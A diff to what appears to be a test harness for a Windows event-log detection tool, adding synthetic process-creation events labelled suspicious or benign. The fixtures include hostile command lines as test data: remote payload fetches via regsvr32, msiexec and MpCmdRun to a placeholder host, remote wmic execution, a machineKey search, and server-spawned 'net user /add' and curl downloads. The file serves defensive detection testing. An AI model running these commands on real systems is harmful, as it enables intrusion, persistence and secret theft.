@@ -83,8 +83,21 @@ const COMMANDS = [
   ["ev-proxy", "regsvr32.exe", "regsvr32 /s /n /u /i:https://files.example/a.sct scrobj.dll"], ["", "regsvr32.exe", "regsvr32 /s C:\\Program Files\\Example\\a.dll"], ["ev-proxy", "rundll32.exe", "rundll32.exe dfshim.dll,ShOpenVerbApplication https://files.example/a.application"], ["", "rundll32.exe", "rundll32.exe shell32.dll,Control_RunDLL desk.cpl"],
   ["ev-process", "MpCmdRun.exe", "MpCmdRun.exe -DownloadFile -url https://files.example/a.exe -path C:\\ProgramData\\a.exe"], ["", "MpCmdRun.exe", "MpCmdRun.exe -Scan -ScanType 1"], ["ev-proxy", "msiexec.exe", "msiexec /q /i https://files.example/a.msi"], ["", "msiexec.exe", "msiexec /i C:\\Install\\a.msi /qn"],
   ["ev-proxy", "wmic.exe", "wmic /node:10.0.0.5 process call create \"cmd /c whoami\""], ["", "wmic.exe", "wmic os get caption"], ["ev-proxy", "ssh.exe", "ssh -o ProxyCommand=\"mshta.exe a\" a"], ["", "ssh.exe", "ssh j.example@fs01.example.test"], ["ev-proxy", "conhost.exe", "conhost.exe --headless cmd /c a.bat"], ["", "conhost.exe", "conhost.exe 0xffffffff -ForceV1"],
+  ["ev-proxy", "MSBuild.exe", "MSBuild.exe C:\\ProgramData\\DeviceHealth\\project.xml"], ["", "MSBuild.exe", "MSBuild.exe C:\\Users\\j.example\\source\\shop\\shop.csproj /p:Configuration=Release"], ["", "MSBuild.exe", "MSBuild.exe C:\\ProgramData\\Jenkins\\.jenkins\\workspace\\shop\\build.xml"],
+  ["ev-machine-key", "findstr.exe", "findstr /S machineKey C:\\inetpub\\wwwroot\\web.config"], ["", "powershell.exe", "powershell Update-SPMachineKey -WebApplication https://intranet.example.test"], ["", "icacls.exe", "icacls C:\\ProgramData\\Microsoft\\Crypto\\RSA\\MachineKeys"],
+  ["", "powershell.exe", "powershell Import-PfxCertificate -Flags MachineKeySet"],
 ];
 
+// What a server program started: [is it told, what started it, the program, the command, the account]. The rule makes one finding for each server.
+const POOL = { SubjectUserSid: sid("S-1-5-82-1111111111-2222222222"), SubjectUserName: "portal", SubjectDomainName: "IIS APPPOOL" }, SQL = { SubjectUserSid: sid("S-1-5-80-1111111111"), SubjectUserName: "MSSQLSERVER", SubjectDomainName: "NT SERVICE" };
+const IIS = SYS + "inetsrv\\w3wp.exe", BASE = "C:\\Program Files\\Microsoft SQL Server\\MSSQL16.MSSQLSERVER\\MSSQL\\Binn\\sqlservr.exe", NET = "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\", TOMCAT = "C:\\Tomcat 9.0\\bin\\tomcat9.exe", PG = "C:\\Program Files\\PostgreSQL\\16\\bin\\postgres.exe";
+const SERVED = [
+  [true, IIS, SYS + "cmd.exe", "cmd.exe /c whoami", POOL], [false, IIS, NET + "csc.exe", "csc.exe /noconfig /fullpaths @\"C:\\Windows\\Temp\\a.cmdline\"", POOL], [false, IIS, NET + "vbc.exe", "vbc.exe /noconfig @\"C:\\Windows\\Temp\\b.cmdline\"", POOL],
+  [true, SYS + "cmd.exe", SYS + "nltest.exe", "nltest /dclist:example", POOL], [false, SYS + "cmd.exe", SYS + "nltest.exe", "nltest /sc_query:example", by], [true, IIS, "C:\\ProgramData\\a.exe", "a.exe -started-by-the-site", POOL], [false, SYS + "svchost.exe", IIS, "w3wp.exe -ap portal", POOL],
+  [true, BASE, SYS + "cmd.exe", "\"cmd.exe\" /c dir c:\\inetpub", SQL], [true, BASE, SYS + "WindowsPowerShell\\v1.0\\powershell.exe", "powershell -c get-process", by], [false, BASE, "C:\\Program Files\\Microsoft SQL Server\\fdlauncher.exe", "fdlauncher.exe -s MSSQL16", SQL],
+  [true, TOMCAT, SYS + "cmd.exe", "cmd /c net user support /add", machine], [true, TOMCAT, SYS + "cmd.exe", "cmd /c curl -o a.txt https://files.example/a", machine], [false, TOMCAT, SYS + "cmd.exe", "cmd /c wkhtmltopdf report.html report.pdf", machine],
+  [false, PG, SYS + "cmd.exe", "cmd.exe /c copy \"pg_wal\\0001\" \"E:\\archive\\0001\"", machine], [false, "C:\\Tools\\not-w3wp.exe", SYS + "cmd.exe", "cmd /c echo not the server", by],
+];
 const says = {}, bytesOf = (cases, commands = []) => evtx.log({ channel: cases[0][1], computer: "DC01.example.test", events: cases.map(([, , id, provider, data, who], i) => ({ id, t: T + CASES.indexOf(cases[i]) * 60, provider: provider || cases[0][1].split("/")[0], sid: who || "S-1-5-18", data }))
   .concat(commands.map(([, name, line], i) => ({ id: 4688, t: T + (i + 10) * 86400, provider: "Security", sid: "S-1-5-18", data: ran(SYS + name, line) }))) }); // a day apart, so that nothing else is near
 for (const one of CASES) {
@@ -93,6 +106,9 @@ for (const one of CASES) {
 }
 const files = [], LOGS = "C/Windows/System32/winevt/Logs/";
 for (const channel of new Set(CASES.map((c) => c[1]))) files.push([LOGS + channel.replace("/", "%4") + ".evtx", bytesOf(CASES.filter((c) => c[1] === channel), channel === "Security" ? COMMANDS : [])]);
+// In a log Windows put aside when it was full, which has a name of its own.
+files.push([LOGS + "Archive-Security-2026-08-01-02-10-33-512.evtx", evtx.log({ channel: "Security", computer: "DC01.example.test", events: SERVED.map(([, ParentProcessName, name, line, who], i) =>
+  ({ id: 4688, t: T + (i + 100) * 86400, provider: "Security", sid: "S-1-5-18", data: { ...ran(name, line), ...who, ParentProcessName } })) })]);
 
 // ---- the registry's part
 const S = "ControlSet001\\", U = "Software\\", at = (n) => T + 86400 + n * 60;
@@ -150,8 +166,10 @@ global.postMessage = (d) => {
   if (!d.id) return;
   if (d.error) stop(d.error);
   const found = d.result.findings.filter((f) => !f.event || !COMMANDS.some(([, , line]) => line === f.event.command)).map((f) => [f.rule, f.name || "", f.calm || "", f.count || 1]);
+  const told = d.result.findings.filter((f) => f.rule === "ev-server-command").map((f) => [f.event.what, f.names.map((n) => n.split("  ").slice(2).join("  "))]);
+  const served = { told, want: SERVED.filter(([yes]) => yes).map(([, , , line]) => line), not: SERVED.filter(([yes]) => !yes).map(([, , , line]) => line) };
   const commands = COMMANDS.map(([want, , line]) => [want, line, d.result.findings.filter((f) => f.event && f.event.command === line).map((f) => f.rule)]);
-  process.stdout.write(JSON.stringify({ says, registry, quiet, found, commands }), () => process.exit(0));
+  process.stdout.write(JSON.stringify({ says, registry, quiet, found, commands, served }), () => process.exit(0));
 };
 window.JEB_WORKER();
 global.onmessage({ data: { type: "load", rules: window.JEB_RULES, includeDeleted: false, files: files.map(([p, b]) => ({ path: p, file: new File([b], p.split("/").pop()) })) } });
